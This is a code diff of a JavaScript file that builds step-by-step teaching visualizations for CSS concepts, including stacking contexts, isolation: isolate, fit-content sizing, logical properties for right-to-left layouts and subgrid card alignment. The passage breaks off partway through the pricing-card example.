+                { stage: g({ cardA: "n-idle", tip: "n-act", cardB: "n-cmp" }, { cardA: "transform removed: no context", tip: "now compared in root" }, { "cardA>tip": "e-act" }), note: "Fix 1: remove the leftover <code>transform</code> (here: the <code>forwards</code> fill of the animation). <code>.card-a</code> is no longer a stacking context." },
+                { stage: g({ tip: "n-done", cardB: "n-cmp" }, { tip: "99999 > 1: on top" }), note: "Now the tooltip competes directly in the root context, and <code>99999</code> beats <code>1</code>." },
+                { stage: g({ cardA: "n-cmp", tip: "n-done", cardB: "n-cmp" }, { tip: "popover: in the top layer" }, {}, { tip: ".tooltip[popover]" }), note: "Fix 2: if the transform must stay, make the tooltip a <code>popover</code>. The top layer is painted above every stacking context." },
+                { stage: g({ root: "n-done", tip: "n-done" }, { tip: "compare contexts first" }), note: "<b>Conclusion.</b> <code>z-index</code> works only inside its stacking context. When a huge value loses, look for the ancestor that created the context, such as <code>transform</code> or <code>opacity</code>." },
             ]);
         },
     };
 
     VIZ["q25-isolation-stacking"] = {
         title: "Containing z-index: -1 Flourishes With isolation: isolate",
-        legend: [["lg-out", "sinks behind dark panel!"], ["lg-done", "sealed between panel & text"]],
+        legend: [["lg-act", "current step"], ["lg-out", "sinks behind dark panel!"], ["lg-done", "between panel & text"]],
         options: [
             { value: "isolated", label: "Optimal: .highlight { isolation: isolate }" },
             { value: "sunk", label: "Baseline: Unisolated ::before { z-index: -1 }" },
         ],
         build(opt = "isolated") {
+            const paint = (names, marks = {}, tags = {}) => namedRow("painted 1st -> last", names, marks, tags);
+            const step = (stage, seen, c, note) => ({ stage: stackHTML(stage, flagRow("user sees", [{ t: seen, c }])), note });
             if (opt === "sunk") {
+                const full = ["root background", "::before (z: -1)", ".feature-panel bg", "h2 text"];
                 return trace([
-                    {
-                        stage: rowHTML("Paint Stack Setup", [{ t: "Root -> .feature-panel (bg: #11151a, NO stacking context) -> h2 -> ::before (z:-1)", c: "is-act" }]),
-                        note: "Neither <code>.feature-panel</code> nor <code>h2</code> establishes a Stacking Context.",
-                    },
-                    {
-                        stage: cellsHTML(["1. Root bg", "2. ::before (z-index: -1)!", "3. .feature-panel #11151a bg!", "4. h2 text"], { 1: "is-out", 2: "is-active" }, { 1: "HIDDEN!", 2: "covers #2!" }),
-                        note: "In the 7-step paint order, negative <code>z-index: -1</code> sinks to Step 2 of the root context — <b>behind</b> <code>.feature-panel</code>'s Step 3 background!",
-                    },
-                    {
-                        stage: rowHTML("Visual Bug", [{ t: "Teal highlight bar disappears completely behind #11151a card!", c: "is-out" }]),
-                        note: "Developers often respond by littering magic <code>z-index: 1</code> and <code>z-index: 2</code> numbers across panels.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Add isolation: isolate directly on h2.highlight-clean", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Unisolated negative <code>z-index</code> children fall all the way to the nearest ancestor Stacking Context's floor.",
-                    },
+                    step(paint([".feature-panel", "h2", "h2::before"], { 0: "is-active" }), "goal: teal bar behind the heading", "is-act", "The markup is a dark panel with a heading. A teal <code>::before</code> bar should sit behind the heading text."),
+                    step(paint(["::before", "h2 text"], { 0: "is-active" }, { 0: "z-index: -1" }), "bar should go behind the text", "is-act", "To get the bar behind the letters, the developer gives it <code>z-index: -1</code>."),
+                    step(paint(["html: context", "panel: none", "h2: none"], { 0: "is-done", 1: "is-out", 2: "is-out" }), "only the root is a stacking context", "is-cmp", "<code>h2</code> has <code>position: relative</code> but no <code>z-index</code>, so it creates no context. The panel creates none either. The <code>-1</code> belongs to the root."),
+                    step(paint(["root background"], { 0: "is-done" }), "page background", "is-cmp", "The root context paints back to front. First comes its own background."),
+                    step(paint(["root background", "::before (z: -1)"], { 1: "is-active" }), "bar is visible for this moment", "is-act", "Second come children with a negative <code>z-index</code>. The bar is painted now, very early."),
+                    step(paint(full.slice(0, 3), { 1: "is-out", 2: "is-active" }, { 1: "covered", 2: "covers it" }), "dark panel, no bar", "is-out", "Then the normal blocks are painted. The panel's <code>#11151a</code> background covers the bar completely."),
+                    step(paint(full, { 1: "is-out" }, { 1: "hidden" }), "heading with no highlight", "is-out", "The heading text is painted on the panel. The bar exists in DevTools but cannot be seen."),
+                    step(paint(full, { 1: "is-out" }), "magic numbers do not solve it", "is-out", "Adding <code>z-index: 1</code> and <code>2</code> to panels and text only creates more levels to manage."),
+                    step(paint(["panel bg", "::before", "h2 text"], { 1: "is-done" }), "needed: a floor on the h2", "is-done", "<b>Conclusion.</b> A negative <code>z-index</code> child sinks to the floor of the nearest stacking context. Make the heading that context with <code>isolation: isolate</code>."),
                 ]);
             }
+            const order = [".feature-panel bg", "::before (z: -1)", "h2 text"];
             return trace([
-                {
-                    stage: rowHTML("1. Seal Local Floor", [{ t: "h2.highlight-clean { position: relative; isolation: isolate }", c: "is-act" }]),
-                    note: "Step 1: <code>isolation: isolate</code> creates a dedicated local Stacking Context on <code>&lt;h2&gt;</code> with zero magic <code>z-index</code> numbers.",
-                },
-                {
-                    stage: cellsHTML(["1. .feature-panel #11151a bg", "2. [h2 floor] ::before (z:-1)", "3. [h2 inline] heading glyphs"], { 0: "is-dim", 1: "is-done", 2: "is-done" }, { 1: "SEALED!", 2: "on top" }),
-                    note: "Step 2: Now <code>::before { z-index: -1 }</code> stops at <code>&lt;h2&gt;</code>'s floor — directly above <code>#11151a</code> and directly behind the heading letters!",
-                },
-                {
-                    stage: rowHTML("3. Zero Side Effects", [{ t: "Doesn't hijack position:fixed or invent competing z-index tiers", c: "is-done" }]),
-                    note: "Step 3: Neighboring dropdowns and sibling cards remain completely unaffected.",
-                },
-                {
-                    stage: rowHTML("Verified", [{ t: "Crisp teal bar behind heading text on any opaque card surface", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>isolation: isolate</code> is the cleanest, zero-side-effect tool for sealing negative <code>z-index</code> pseudo-elements and blend modes.",
-                },
+                step(paint(["panel", "h2", "h2::before"], { 0: "is-active" }), "goal: teal bar behind the heading", "is-act", "The same dark panel and heading. The teal <code>::before</code> bar has <code>z-index: -1</code>."),
+                step(paint(["h2 { isolation: isolate }"], { 0: "is-active" }), "heading starts its own context", "is-act", "<code>isolation: isolate</code> makes the <code>h2</code> a stacking context. It changes nothing else."),
+                step(paint(order.slice(0, 1), { 0: "is-done" }), "dark panel", "is-cmp", "The panel background is painted first. The whole <code>h2</code> group comes after it."),
+                step(paint(order.slice(0, 2), { 1: "is-done" }, { 1: "floor = h2" }), "teal bar on the panel", "is-done", "Inside the <code>h2</code> context, the negative child is painted first. It cannot sink below this context, so it lands on top of the panel."),
+                step(paint(order, { 1: "is-done", 2: "is-done" }, { 2: "on top" }), "text on the teal bar", "is-done", "Then the heading letters are painted over the bar. This is the wanted picture."),
+                step(paint(["other cards", "dropdowns"], { 0: "is-done", 1: "is-done" }), "neighbours unchanged", "is-done", "The <code>-1</code> is now local, so no other card or dropdown needs a new <code>z-index</code>."),
+                step(paint(["isolation: isolate", "z-index: 0 + position"], { 0: "is-done", 1: "is-cmp" }), "both make a context", "is-cmp", "<code>position: relative; z-index: 0</code> would work too, but it looks like a layer number. <code>isolation: isolate</code> states the intent."),
+                step(paint(order, { 0: "is-done", 1: "is-done", 2: "is-done" }), "panel, bar, text in order", "is-done", "<b>Conclusion.</b> Put <code>isolation: isolate</code> on the element that owns a <code>z-index: -1</code> decoration, and the decoration stays between the outer background and the text."),
             ]);
         },
     };
 
     VIZ["t26-intrinsic-logical"] = {
         title: "Intrinsic Sizing: min-content (90px) vs max-content (420px) vs fit-content",
-        legend: [["lg-cmp", "min-content / max-content bound"], ["lg-done", "fit-content resolved width"], ["lg-out", "overflow"]],
+        legend: [["lg-act", "current step"], ["lg-cmp", "min-content / max-content bound"], ["lg-done", "fit-content / logical result"], ["lg-out", "overflow"]],
         build() {
+            const box = (label, boxes) => layoutStageSVG(760, 130, label, boxes);
+            const one = (label, w, text, state) => box(label, [{ x: 40, y: 44, w, h: 46, label: text, state }]);
+            const step = (stage, chip, note) => ({ stage: stackHTML(stage, flagRow("rule", [{ t: chip, c: "is-act" }])), note });
+            const dirBoxes = (rtl) => [
+                { x: rtl ? 640 : 40, y: 44, w: 80, h: 46, label: "start", state: "n-done" },
+                { x: 150, y: 44, w: 460, h: 46, label: rtl ? "<- words flow" : "words flow ->", state: "n-idle" },
+                { x: rtl ? 40 : 640, y: 44, w: 80, h: 46, label: "end", state: "n-cmp" },
+            ];
             return trace([
-                {
-                    stage: layoutStageSVG(760, 130, "600px Container | Phrase min-content = 90px, max-content = 420px", [
-                        { x: 40, y: 38, w: 96, h: 32, label: "min-c (90)", state: "n-cmp" },
-                        { x: 150, y: 38, w: 380, h: 32, label: "fit-content = 420px (shrink-wraps 1 line!)", state: "n-done" },
-                    ]),
-                    note: "At <code>600px</code> available space: <code>fit-content</code> = <code>min(420, max(90, 600)) = 420px</code> (hugs short phrase without stretching to 600px!).",
-                },
-                {
-                    stage: layoutStageSVG(760, 130, "260px Narrow Mobile Container: max-content Overflows, fit-content Wraps!", [
-                        { x: 40, y: 34, w: 260, h: 32, label: "fit-content = 260px (wraps onto 2 lines!)", state: "n-done" },
-                        { x: 40, y: 74, w: 420, h: 30, label: "max-content = 420px (+160px OVERFLOW!)", state: "n-out" },
-                    ]),
-                    note: "At <code>260px</code> available space: <code>fit-content</code> = <code>min(420, max(90, 260)) = 260px</code> — wrapping safely where <code>max-content</code> overflows!",
-                },
-                {
-                    stage: rowHTML("60px Micro Slot", [{ t: "min(420, max(90, 60)) = 90px -> stops cleanly at longest-word min-content floor", c: "is-cmp" }]),
-                    note: "Below <code>90px</code>, <code>fit-content</code> stops at <code>min-content (90px)</code> (<code>overflow-wrap: anywhere</code> lowers that floor; <code>break-word</code> does not).",
-                },
-                {
-                    stage: rowHTML("Flow-Relative Axes", [{ t: "inline-size + margin-inline-start + border-inline-start -> auto-flips in RTL!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>fit-content</code> combines shrink-wrapping with responsive line wrapping, and logical properties internationalize layouts automatically.",
-                },
+                step(one("The narrowest size", 130, "min-content 90", "n-cmp"), "inline-size: min-content", "<code>min-content</code> breaks at every chance. The box is as wide as the longest word: <code>90px</code> here."),
+                step(one("The widest size", 500, "max-content 420: one line", "n-cmp"), "inline-size: max-content", "<code>max-content</code> never wraps. The whole phrase sits on one line of <code>420px</code>."),
+                step(one("600px available", 500, "fit-content = 420", "n-done"), "min(420, max(90, 600)) = 420", "In a <code>600px</code> container, <code>fit-content</code> stops at the text width. It does not stretch to <code>600px</code>."),
+                step(box("260px available", [{ x: 40, y: 36, w: 260, h: 30, label: "fit-content = 260: wraps", state: "n-done" }, { x: 40, y: 74, w: 420, h: 30, label: "max-content = 420: overflows", state: "n-out" }]), "min(420, max(90, 260)) = 260", "In a <code>260px</code> container, <code>fit-content</code> takes the space and wraps. <code>max-content</code> would stick out by <code>160px</code>."),
+                step(box("60px available", [{ x: 40, y: 36, w: 60, h: 30, label: "slot", state: "n-idle" }, { x: 40, y: 74, w: 130, h: 30, label: "fit-content = 90", state: "n-cmp" }]), "min(420, max(90, 60)) = 90", "Below the longest word <code>fit-content</code> does not shrink any more. It stays at <code>90px</code>."),
+                step(one("Center a short heading", 500, "heading pill, centered", "n-done"), "inline-size: fit-content; margin-inline: auto", "Because the box now has its own width, <code>margin-inline: auto</code> can center it without a flex wrapper."),
+                step(box('English, dir="ltr"', dirBoxes(false)), "margin-inline-start = margin-left", "Logical properties name sides by the text flow. In English the <b>inline start</b> is the left side."),
+                step(box('Arabic, dir="rtl"', dirBoxes(true)), "margin-inline-start = margin-right", "With <code>dir=\"rtl\"</code> the same property means the right side. The layout mirrors with no extra CSS."),
+                step(box('writing-mode: vertical-rl', [{ x: 560, y: 36, w: 160, h: 66, label: "inline: top down", state: "n-done" }, { x: 380, y: 36, w: 160, h: 66, label: "next line: left", state: "n-cmp" }]), "inline-size = height here", "In vertical writing the inline axis runs from top to bottom, and lines stack from right to left. <code>inline-size</code> follows the text."),
+                step(one("Result", 680, "content decides the size, direction decides the sides", "n-done"), "fit-content + logical properties", "<b>Conclusion.</b> <code>fit-content</code> hugs short text and wraps long text, and logical properties make the same CSS work in every writing direction."),
             ]);
         },
     };
 
     VIZ["q26-logical-rtl"] = {
         title: "LTR / RTL Callout & CTA Bar: Physical left/right vs Flow-Relative Logical CSS",
-        legend: [["lg-out", "backwards in Arabic RTL"], ["lg-done", "flips automatically for LTR & RTL"]],
+        legend: [["lg-act", "current step"], ["lg-out", "wrong in Arabic RTL"], ["lg-done", "correct for this direction"]],
         options: [
             { value: "logical", label: "Optimal: border-inline-start + margin-inline-start + :dir(rtl)" },
             { value: "physical", label: "Baseline: border-left + margin-left: auto" },
         ],
         build(opt = "logical") {
+            /* The callout is a flex row: accent stripe, text, button */
+            const bar = (label, stripeX, stripeState, textX, textLabel, textState, btnX, btnLabel, btnState) =>
+                layoutStageSVG(760, 124, label, [
+                    { x: stripeX, y: 38, w: 12, h: 52, label: "", state: stripeState },
+                    { x: textX, y: 38, w: 260, h: 52, label: textLabel, state: textState },
+                    { x: btnX, y: 38, w: 140, h: 52, label: btnLabel, state: btnState },
+                ]);
+            const step = (stage, chip, c, note) => ({ stage: stackHTML(stage, flagRow("css", [{ t: chip, c }])), note });
+            const ltr = (ss, ts, bs, btnX = 580, arrow = "Next ->") => bar('dir="ltr": English', 40, ss, 68, "English text", ts, btnX, arrow, bs);
             if (opt === "physical") {
+                const rtl = (ss, ts, bs, textX = 460, btnX = 306) => bar('dir="rtl": Arabic', 40, ss, textX, "Arabic text", ts, btnX, "Next ->", bs);
                 return trace([
-                    {
-                        stage: layoutStageSVG(760, 124, "English <html dir='ltr'>: Physical border-left & margin-left: auto Look OK", [
-                            { x: 40, y: 38, w: 12, h: 52, label: "|", state: "n-done" },
-                            { x: 60, y: 38, w: 380, h: 52, label: "Text starts on left...", state: "n-idle" },
-                            { x: 580, y: 38, w: 140, h: 52, label: "Continue ->", state: "n-done" },
-                        ]),
-                        note: "In English LTR, physical <code>left</code> happens to coincide with <code>inline-start</code>.",
-                    },
-                    {
-                        stage: layoutStageSVG(760, 124, "Arabic <html dir='rtl'>: Accent Stuck on Trailing Left + Arrow Points Backward!", [
-                            { x: 40, y: 38, w: 12, h: 52, label: "|", state: "n-out" },
-                            { x: 60, y: 38, w: 140, h: 52, label: "Continue ->", state: "n-out" },
-                            { x: 340, y: 38, w: 380, h: 52, label: "...Arabic text starts on RIGHT (no accent!)", state: "n-out" },
-                        ]),
-                        note: "In Arabic RTL, <code>border-left</code> stays stuck on the trailing left edge and <code>→</code> points backward against reading flow!",
-                    },
-                    {
-                        stage: rowHTML("Maintenance Burden", [{ t: "Forces writing duplicate [dir='rtl'] override rules for every component!", c: "is-out" }]),
-                        note: "Physical directions double your directional CSS maintenance surface.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Author flow-relative inline-start / inline-end from day one", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Replace physical <code>left</code>/<code>right</code> layout rules with logical <code>inline-start</code>/<code>inline-end</code>.",
-                    },
+                    step(ltr("n-done", "n-idle", "n-idle", 340), "border-left: 3px solid; text-align: left", "is-act", "The callout bar is a flex row. Its stripe is written as <code>border-left</code>, which in English is the side where reading starts."),
+                    step(ltr("n-done", "n-idle", "n-done"), ".next { margin-left: auto }", "is-done", "<code>margin-left: auto</code> takes the free space and pushes <code>Next</code> to the far end. In English everything looks right."),
+                    step(rtl("n-idle", "n-idle", "n-idle"), '<html dir="rtl">', "is-act", "The page is translated to Arabic. The flex row now starts at the right: text first, then the button to its left."),
+                    step(rtl("n-out", "n-idle", "n-idle"), "border-left stays left", "is-out", "The stripe is still on the left. That is now the <b>end</b> of the line, far from where the Arabic reader starts."),
+                    step(rtl("n-out", "n-idle", "n-out"), "margin-left: auto", "is-out", "The auto margin is still on the button's left. The free space lands at the far left, so <code>Next</code> stays glued to the text instead of sitting at the end."),
+                    step(rtl("n-out", "n-out", "n-out"), "text-align: left; padding-left: 16px", "is-out", "<code>text-align: left</code> pushes Arabic lines to their end side, and the padding is on the wrong side too."),
+                    step(rtl("n-out", "n-out", "n-out"), "arrow still points right", "is-out", "In right-to-left reading, forward is to the left. The arrow now points back."),
+                    step(rtl("n-out", "n-idle", "n-out"), '[dir="rtl"] .callout { ... }', "is-cmp", "Patching this needs a second rule for every physical property in every component."),
+                    step(rtl("n-out", "n-out", "n-out"), "left / right never flip", "is-out", "<b>Conclusion.</b> Physical <code>left</code> and <code>right</code> ignore the writing direction. Use <code>inline-start</code> and <code>inline-end</code> instead."),
                 ]);
             }
+            const rtl = (ss, ts, bs, arrow) => bar('dir="rtl": Arabic', 708, ss, 432, "Arabic text", ts, 40, arrow, bs);
             return trace([
-                {
-                    stage: layoutStageSVG(760, 124, "1. <html dir='ltr'>: inline-start = Left | inline-end = Right", [
-                        { x: 40, y: 38, w: 12, h: 52, label: "|", state: "n-done" },
-                        { x: 60, y: 38, w: 380, h: 52, label: "Encrypted traffic (text-align: start)", state: "n-done" },
-                        { x: 580, y: 38, w: 140, h: 52, label: "Continue ->", state: "n-done" },
-                    ]),
-                    note: "In LTR, <code>border-inline-start</code> draws on the left and <code>margin-inline-start: auto</code> pushes the button right.",
-                },
-                {
-                    stage: layoutStageSVG(760, 124, "2. <html dir='rtl'>: SAME CSS Auto-Mirrors Border, Alignment & CTA!", [
-                        { x: 40, y: 38, w: 140, h: 52, label: "<- Continue", state: "n-done" },
-                        { x: 320, y: 38, w: 380, h: 52, label: "Arabic prose aligned right (inline-start)", state: "n-done" },
-                        { x: 708, y: 38, w: 12, h: 52, label: "|", state: "n-done" },
-                    ]),
-                    note: "Flipping <code>dir=\"rtl\"</code> moves <code>border-inline-start</code> to the right, pushes CTA left, and aligns text right automatically!",
-                },
-                {
-                    stage: rowHTML("3. Directional Icon", [{ t: ".icon-next:dir(rtl) { transform: scaleX(-1) } mirrors '->' to '<-'", c: "is-done" }]),
-                    note: "<code>:dir(rtl)</code> mirrors directional arrows while non-directional icons (magnifying glass, checkmark) stay unflipped.",
-                },
-                {
-                    stage: rowHTML("Verified", [{ t: "1 stylesheet supports English LTR, Arabic/Hebrew RTL, and vertical modes", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Logical properties plus <code>:dir(rtl)</code> icon mirroring give effortless bi-directional support.",
-                },
+                step(ltr("n-idle", "n-idle", "n-idle", 340), "one stylesheet for both directions", "is-act", "The same flex callout, now written with logical properties. First it renders in English."),
+                step(ltr("n-done", "n-idle", "n-idle", 340), "border-inline-start: 3px solid", "is-act", "<code>inline-start</code> is the left side in <code>ltr</code>, so the stripe appears on the left."),
+                step(ltr("n-done", "n-done", "n-idle", 340), "padding-inline: 1rem; text-align: start", "is-act", "Padding covers both inline sides and <code>text-align: start</code> aligns the text to the reading start."),
+                step(ltr("n-done", "n-done", "n-done"), "margin-inline-start: auto", "is-done", "The auto margin on the start side of the button pushes it to the far end of the row."),
+                step(bar('dir="rtl": Arabic', 708, "n-act", 432, "Arabic text", "n-idle", 280, "Next ->", "n-idle"), '<html dir="rtl">', "is-act", "Switching to <code>rtl</code> changes only the meaning of start and end. The stripe moves to the right, where Arabic reading begins."),
+                step(rtl("n-done", "n-done", "n-idle", "Next ->"), "text-align: start = right", "is-done", "The text aligns to the right without any new rule."),
+                step(rtl("n-done", "n-done", "n-act", "Next ->"), "margin-inline-start = margin-right", "is-done", "The button's auto margin is now on its right side, so it goes to the far left end. Its arrow still points right."),
+                step(rtl("n-done", "n-done", "n-done", "<- Next"), ".icon-next:dir(rtl) { transform: scaleX(-1) }", "is-done", "Pictures do not flip by themselves. <code>:dir(rtl)</code> mirrors the arrow icon so it points forward."),
+                step(rtl("n-done", "n-done", "n-done", "<- Next"), "0 duplicated [dir] blocks", "is-done", "<b>Conclusion.</b> Logical properties flip spacing, borders and alignment automatically; only directional icons need one <code>:dir(rtl)</code> rule."),
             ]);
         },
     };
 
+    /* Frame list from [stage, note] pairs (Topics 27-29) */
+    const pairs = (list) => list.map(([stage, note]) => ({ stage, note }));
+
+    /* Schematic SVG: a list of [x, y, w, h, label, state] boxes and [x, y, text] captions */
+    const sketch = (H, boxes, caps = []) =>
+        svgHTML(
+            760,
+            H,
+            boxes.map((b) => boxHTML(b[0], b[1], b[2], b[3], b[4], b[5] || "n-idle")).join("") +
+            caps.map((c) => capHTML(c[0], c[1], c[2], c[3] || "middle")).join("")
+        );
+
+    const one = (title, items) => panesHTML([{ title, items: items.map(([text, cls]) => ({ text, cls })) }]);
+
     VIZ["t27-subgrid-breakout"] = {
         title: "CSS subgrid Cross-Card Row Alignment & Named-Line Breakout Tracks",
-        legend: [["lg-done", "laser-aligned shared subgrid track"], ["lg-act", "tallest content sets row height"]],
+        legend: [["lg-done", "aligned on a shared track"], ["lg-act", "content that sets the track size"], ["lg-out", "misaligned"]],
         build() {
-            return trace([
-                {
-                    stage: layoutStageSVG(760, 162, "Row 1 (Headers): Card 2 Wraps to 58px -> Lifts All 3 Headers to 58px!", [
-                        { x: 36, y: 34, w: 216, h: 44, label: "Pro (58px shared row 1)", state: "n-done" },
-                        { x: 272, y: 34, w: 216, h: 44, label: "Enterprise Multi-Region (58px)", state: "n-act" },
-                        { x: 508, y: 34, w: 216, h: 44, label: "Custom (58px shared row 1)", state: "n-done" },
-                    ]),
-                    note: "Step 1: With <code>grid-row: span 3; grid-template-rows: subgrid;</code>, Card 2's 2-line title expands shared Row 1 across all three cards!",
-                },
-                {
-                    stage: layoutStageSVG(760, 162, "Row 2 (Bodies): Card 3's 112px Body Aligns All 3 Descriptions & Dividers!", [
-                        { x: 36, y: 84, w: 216, h: 58, label: "Body 1 (112px shared row 2)", state: "n-done" },
-                        { x: 272, y: 84, w: 216, h: 58, label: "Body 2 (112px shared row 2)", state: "n-done" },
-                        { x: 508, y: 84, w: 216, h: 58, label: "Long Body 3 (sets 112px!)", state: "n-act" },
-                    ]),
-                    note: "Step 2: Every card's body starts at the exact same Y-coordinate (<code>y = 58px</code>) and stretches cleanly to <code>112px</code>.",
-                },
-                {
-                    stage: rowHTML("Row 3 (Footers)", [{ t: "$49/mo | $299/mo | Contact Sales -> locked on identical baseline (44px)", c: "is-done" }]),
-                    note: "Step 3: Price footers align on a shared horizontal track while each <code>&lt;article&gt;</code> keeps its semantic DOM wrapper intact!",
-                },
-                {
-                    stage: rowHTML("Named-Line Breakout", [{ t: "[full-start] 1fr [popout-start] 0..5rem [content-start] 65ch [content-end] ... [full-end]", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>subgrid</code> aligns nested grandchildren across sibling cards, and named grid lines replace buggy <code>100vw</code> breakout hacks.",
-                },
+            const xs = [36, 272, 508];
+            const grid = (head, body, foot, caps) => {
+                const boxes = [];
+                xs.forEach((x, i) => {
+                    boxes.push([x, 34, 216, head[i][0], head[i][1], head[i][2]]);
+                    const by = 34 + head[i][0] + 6;
+                    if (body) boxes.push([x, by, 216, body[i][0], body[i][1], body[i][2]]);
+                    if (foot) boxes.push([x, by + body[i][0] + 6, 216, 44, foot[i][0], foot[i][1]]);
+                });
+                return sketch(286, boxes, [[380, 20, caps]]);
+            };
+            const heads = [[32, "Pro 32px", "n-out"], [58, "Enterprise 58px", "n-act"], [32, "Team 32px", "n-out"]];
+            const headsOk = [[58, "Pro 58px", "n-done"], [58, "Enterprise 58px", "n-act"], [58, "Team 58px", "n-done"]];
+            const bodies = [[70, "body 70px", "n-idle"], [70, "body 70px", "n-idle"], [112, "long body 112px", "n-act"]];
+            const bodiesOk = [[112, "body 112px", "n-done"], [112, "body 112px", "n-done"], [112, "long body 112px", "n-act"]];
+            const feet = [["$49 / mo", "n-done"], ["$299 / mo", "n-done"], ["Contact sales", "n-done"]];
+            const track = "[full-start] minmax(1rem,1fr) [popout-start] minmax(0,4rem) [content-start] min(65ch,100% - 2rem) [content-end] ... [full-end]";
+            const article = (hi, caps) =>
+                sketch(180, [
+                    [20, 34, 720, 32, ".banner: grid-column: full", hi === "full" ? "n-done" : "n-idle"],
+                    [110, 76, 540, 32, "figure, pre: grid-column: popout", hi === "popout" ? "n-done" : "n-idle"],
+                    [200, 118, 360, 32, "p, h2: grid-column: content", hi === "content" ? "n-done" : "n-idle"],
+                ], [[380, 20, caps], [20, 170, "full", "start"], [110, 170, "popout", "start"], [200, 170, "content", "start"]]);
+            return pairs([
+                [grid(heads, bodies, null, "Each card lays out its own content"),
+                    "Three cards sit in one row. Card 2 has a two-line title (<code>58px</code>) and card 3 a long description (<code>112px</code>). Cards cannot see each other, so their dividers do not line up."],
+                [codeHTML([".tier-card {", "    display: grid;", "    grid-row: span 3;", "    grid-template-rows: subgrid;", "}"], { 2: "is-act", 3: "is-act" }),
+                    "Each card now takes <code>3</code> rows of the parent grid with <code>grid-row: span 3</code> and passes them to its header, body and footer with <code>subgrid</code>."],
+                [grid(headsOk, bodies, null, "Shared row 1: tallest header wins"),
+                    "Row 1 is sized from all three headers together. The tallest is <code>58px</code>, so every header track becomes <code>58px</code> and all bodies start at the same height."],
+                [grid(headsOk, bodiesOk, null, "Shared row 2: tallest body wins"),
+                    "Row 2 works the same way. Card 3 needs <code>112px</code>, so the other two bodies stretch to <code>112px</code> too."],
+                [grid(headsOk, bodiesOk, feet, "Shared row 3: footers on one line"),
+                    "Row 3 holds the footers. All three prices start at the same height, with no fixed pixel heights anywhere."],
+                [one("Gap and markup", [["parent gap is inherited by the subgrid", "is-done"], ["row-gap: 8px on .tier-card overrides it", "is-act"], ["each <article> keeps its own header, body, footer", "is-done"]]),
+                    "The subgrid inherits the parent's <code>gap</code>, and you may override <code>row-gap</code> locally. The HTML stays one <code>&lt;article&gt;</code> per card."],
+                [codeHTML(["article {", "  grid-template-columns:", "    [full-start] minmax(1rem, 1fr)", "    [popout-start] minmax(0, 4rem)", "    [content-start] min(65ch, 100% - 2rem) [content-end]", "    minmax(0, 4rem) [popout-end]", "    minmax(1rem, 1fr) [full-end];", "}"], { 4: "is-act" }),
+                    "The second tool is named grid lines. One <code>5</code>-track template on <code>&lt;article&gt;</code> names where the text, the wider figures and the full-bleed banners start and end."],
+                [article("content", "Default: every child in the content track"),
+                    "Ordinary children use <code>grid-column: content</code>, so text stays at a readable <code>65ch</code> width."],
+                [article("popout", "Wider: popout lines"),
+                    "A code block or figure uses <code>grid-column: popout</code> and gets up to <code>4rem</code> extra on each side."],
+                [article("full", "Edge to edge: full lines"),
+                    "<b>Conclusion.</b> <code>subgrid</code> aligns the insides of sibling cards, and named lines do full-bleed layouts without <code>100vw</code> hacks or extra wrappers."],
             ]);
         },
     };
 
     VIZ["q27-subgrid-cards"] = {
         title: "Pricing Cards Alignment: Independent Flex Columns vs grid-template-rows: subgrid",
-        legend: [["lg-out", "jagged header/body seams"], ["lg-done", "continuous horizontal row tracks"]],
+        legend: [["lg-out", "seams at different heights"], ["lg-done", "shared row tracks"], ["lg-act", "tallest content"]],
         options: [
             { value: "subgrid", label: "Optimal: grid-row: span 3 + grid-template-rows: subgrid" },
             { value: "flex", label: "Baseline: Independent Flex Cards (Jagged Interior!)" },
         ],
         build(opt = "subgrid") {
+            const pro = "Pro";
+            const ent = "Enterprise Multi-Region";
+            const two = (h1, h2, body1, body2, s1, s2, sb, cap, foot) => {
+                const boxes = [
+                    [80, 34, 270, h1, `${pro} header ${h1}px`, s1],
+                    [410, 34, 270, h2, `Enterprise header ${h2}px`, s2],
+                ];
+                if (body1) {
+                    boxes.push([80, 40 + h1, 270, body1, `body starts at ${h1}px`, sb]);
+                    boxes.push([410, 40 + h2, 270, body2, `body starts at ${h2}px`, sb]);
+                }
+                if (foot) {
+                    boxes.push([80, 154, 270, 32, "$49 / month", "n-done"]);
+                    boxes.push([410, 154, 270, 32, "$299 / month", "n-done"]);
+                }
+                return sketch(196, boxes, [[380, 20, cap]]);
+            };
             if (opt === "flex") {
-                return trace([
-                    {
-                        stage: layoutStageSVG(760, 156, "Independent Flex Columns: Header Dividers Misalign by 26px!", [
-                            { x: 80, y: 32, w: 270, h: 30, label: "Pro Header (32px)", state: "n-cmp" },
-                            { x: 80, y: 66, w: 270, h: 68, label: "Pro Body starts @ y=32px!", state: "n-out" },
-                            { x: 410, y: 32, w: 270, h: 52, label: "Enterprise 2-Line Header (58px)", state: "n-cmp" },
-                            { x: 410, y: 88, w: 270, h: 46, label: "Enterprise Body starts @ y=58px!", state: "n-out" },
-                        ]),
-                        note: "Even with <code>margin-top: auto</code> on footers, independent flex cards have zero visibility into sibling header heights!",
-                    },
-                    {
-                        stage: rowHTML("Visual Seam Glitch", [{ t: "Header bottom borders form a broken staircase across the row", c: "is-out" }]),
-                        note: "Readers scanning left-to-right hit staggered divider lines and misaligned feature bullets.",
-                    },
-                    {
-                        stage: rowHTML("Bad Workaround", [{ t: "Hardcoding header { height: 64px } clips 3-line German translations!", c: "is-out" }]),
-                        note: "Guessing fixed pixel heights breaks as soon as text zooms or localizes.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Share parent grid row tracks via grid-row: span 3; grid-template-rows: subgrid", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Flex aligns along 1 axis inside 1 card; <code>subgrid</code> coordinates internal tracks across sibling cards.",
-                    },
+                return pairs([
+                    [one("Two cards, one row", [[`${pro}: "Up to 10 clusters."`, ""], [`${ent}: "Unlimited clusters."`, ""], [".tier-card-flex { display: flex; flex-direction: column }", "is-act"]]),
+                        "Each card is its own flex column. The grid around them only places the two cards side by side."],
+                    [two(32, 58, 0, 0, "n-idle", "n-act", "", "Headers take their own height"),
+                        `The title <code>${ent}</code> wraps to two lines, so its header is <code>58px</code> while the <code>${pro}</code> header stays <code>32px</code>.`],
